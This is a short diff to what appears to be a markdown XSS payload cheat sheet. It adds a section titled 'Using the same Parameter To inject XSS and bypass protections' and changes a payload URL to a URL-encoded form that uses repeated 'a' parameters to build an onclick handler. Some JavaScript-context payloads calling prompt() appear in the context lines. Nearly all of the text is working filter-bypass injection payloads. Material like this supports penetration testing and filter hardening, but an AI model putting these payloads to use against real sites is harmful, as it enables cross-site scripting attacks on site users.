@@ -138,8 +138,10 @@ var a = 'a'*prompt(123)*'a';
 var b = "a"*prompt(456)*"a";
 </script>
 ```
+
+## Using the same Parameter To inject XSS and bypass protections
 ```
-http://yourtarget/whatever?a=<a &a= onclick=prompt(123) &a= >adsf
+http://yourtarget/whatever?a=<a%20&a=%20onclick=prompt(123)%20&a=%20>adsf
 ```
 That would render potentially
 ```html
